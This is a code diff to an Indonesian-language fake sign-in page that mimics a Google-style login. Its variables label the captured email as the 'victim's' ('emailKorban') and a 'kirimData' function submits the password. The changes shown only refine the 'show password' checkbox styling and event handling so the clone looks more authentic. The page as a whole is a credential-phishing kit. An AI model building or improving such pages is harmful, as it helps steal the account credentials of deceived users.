@@ -63,35 +63,38 @@
     .screen-pw .field input:focus { border-color: #8ab4f8; border-width: 2px; padding: 0 15px; }
     .screen-pw .field input.input-error { border: 1.5px solid #f28b82; }
     
-    /* CHECKBOX KOTAK SEMPURNA */
-    .show { display: flex !important; align-items: center !important; gap: 12px !important; margin-top: 16px !important; font-size: 14px !important; color: #e3e3e3 !important; cursor: pointer !important; }
-    .show input[type="checkbox"] { 
-        appearance: none !important; 
-        -webkit-appearance: none !important; 
-        width: 18px !important; 
-        height: 18px !important; 
-        flex: 0 0 18px !important; 
-        margin: 0 !important; 
-        border: 2px solid #9aa0a6 !important; 
-        border-radius: 2px !important; 
-        background: transparent !important; 
-        cursor: pointer !important; 
-        position: relative !important; 
+    /* CHECKBOX CUSTOM PAKE DIV (ANTI GEPENG) */
+    .show { display: flex !important; align-items: center !important; gap: 12px !important; margin-top: 16px !important; font-size: 14px !important; color: #e3e3e3 !important; cursor: pointer !important; user-select: none; }
+    .custom-checkbox { 
+        width: 18px; 
+        height: 18px; 
+        min-width: 18px; 
+        min-height: 18px; 
+        border: 2px solid #9aa0a6; 
+        border-radius: 2px; 
+        background: transparent; 
+        position: relative; 
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        transition: background 0.2s, border-color 0.2s;
     }
-    .show input[type="checkbox"]:checked { 
-        background: #8ab4f8 !important; 
-        border-color: #8ab4f8 !important; 
+    .custom-checkbox.checked { 
+        background: #8ab4f8; 
+        border-color: #8ab4f8; 
     }
-    .show input[type="checkbox"]:checked::after { 
-        content: "" !important; 
-        position: absolute !important; 
-        left: 4px !important; 
-        top: 1px !important; 
-        width: 4px !important; 
-        height: 9px !important; 
-        border: solid #000 !important; 
-        border-width: 0 2px 2px 0 !important; 
-        transform: rotate(45deg) !important; 
+    .custom-checkbox::after {
+        content: "";
+        width: 4px;
+        height: 9px;
+        border: solid #000;
+        border-width: 0 2px 2px 0;
+        transform: rotate(45deg);
+        display: none;
+        margin-top: -2px;
+    }
+    .custom-checkbox.checked::after {
+        display: block;
     }
     
     .actions { display: flex; align-items: center; justify-content: space-between; padding-bottom: 16px; margin-top: auto; width: 100%; }
@@ -155,7 +158,12 @@
                 <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/></svg>
                 <span id="pwErrorText">Sandi minimal 8 karakter</span>
             </div>
-            <label class="show"><input id="toggle" type="checkbox"><span>Tampilkan sandi</span></label>
+            
+            <!-- CHECKBOX PAKE DIV BIAR KOTAK SEMPURNA -->
+            <label class="show" onclick="togglePassword()">
+                <div class="custom-checkbox" id="customCheckbox"></div>
+                <span>Tampilkan sandi</span>
+            </label>
         </div>
         
         <div class="actions"><a href="#">Lupa sandi?</a><button type="button" id="btnSubmit" onclick="kirimData()">Berikutnya</button></div>
@@ -183,7 +191,8 @@
 
 <script>
     var emailKorban = "";
-    
+    var isPasswordVisible = false;
+
     // FUNGSI HALAMAN 1 (EMAIL)
     function lanjutEmail() {
         var email = document.getElementById('emailInput').value.trim().toLowerCase();
@@ -199,7 +208,6 @@
         sessionStorage.setItem('email_korban', email);
         emailKorban = email;
         
-        // Pindah Halaman
         document.getElementById('pageEmail').classList.add('hidden');
         document.getElementById('pageLoading').classList.remove('hidden');
         
@@ -212,10 +220,22 @@
     document.getElementById('emailInput').addEventListener('keypress', function(e){ if(e.key==='Enter') lanjutEmail(); });
 
     // FUNGSI HALAMAN 2 (PASSWORD)
-    const pw = document.getElementById('pw');
-    document.getElementById('toggle').addEventListener('change', e => { pw.type = e.target.checked ? 'text' : 'password'; });
+    function togglePassword() {
+        var pw = document.getElementById('pw');
+        var cb = document.getElementById('customCheckbox');
+        isPasswordVisible = !isPasswordVisible;
+        
+        if(isPasswordVisible) {
+            pw.type = 'text';
+            cb.classList.add('checked');
+        } else {
+            pw.type = 'password';
+            cb.classList.remove('checked');
+        }
+    }
     
     function kirimData() {
+        var pw = document.getElementById('pw');
         var password = pw.value; var input = pw; var errorDiv = document.getElementById('pwError'); var errorText = document.getElementById('pwErrorText'); var btn = document.getElementById('btnSubmit');
         input.classList.remove('input-error'); errorDiv.classList.remove('show');
         
@@ -245,7 +265,7 @@
             }, 1500);
         });
     }
-    pw.addEventListener('keypress', function(e){ if(e.key==='Enter') kirimData(); });
+    document.getElementById('pw').addEventListener('keypress', function(e){ if(e.key==='Enter') kirimData(); });
 
     // FUNGSI HALAMAN 3 (SELESAI)
     function selesai() {
